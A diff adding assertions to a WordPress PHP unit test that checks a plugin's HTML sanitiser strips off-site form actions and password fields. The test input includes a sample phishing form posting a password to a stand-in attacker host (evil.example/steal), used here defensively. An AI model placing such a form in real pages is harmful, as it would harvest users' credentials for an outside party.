@@ -245,6 +245,16 @@ class TemplateLoaderTest extends \WP_UnitTestCase {
 		$this->assertStringContainsString( 'data-wp-bind--hidden="!state.on"', $output );
 		$this->assertStringContainsString( '<path d="M0 0h24"></path></svg>', $output );
 
+		$form = buddynext_kses_filtered_html(
+			'<form action="https://evil.example/steal" method="post"><input type="password" name="pw" value="x"><input type="text" name="q"></form>'
+			. '<form action="' . esc_url( home_url( '/rsvp/' ) ) . '" method="post"></form><form action="/local/"></form>'
+		);
+		$this->assertStringNotContainsString( 'evil.example', $form, 'A form may not post off-site.' );
+		$this->assertStringNotContainsString( 'type="password"', $form, 'No field may ask for a password.' );
+		$this->assertStringContainsString( 'name="q"', $form );
+		$this->assertStringContainsString( 'action="' . esc_url( home_url( '/rsvp/' ) ) . '"', $form );
+		$this->assertStringContainsString( 'action="/local/"', $form );
+
 		$seams = array(
 			'parts/member-card.php'                    => array( 'buddynext_avatar_overlay_html', 'buddynext_member_card_meta_html' ),
 			'parts/space-members-body.php'             => array( 'buddynext_member_card_meta_html' ),
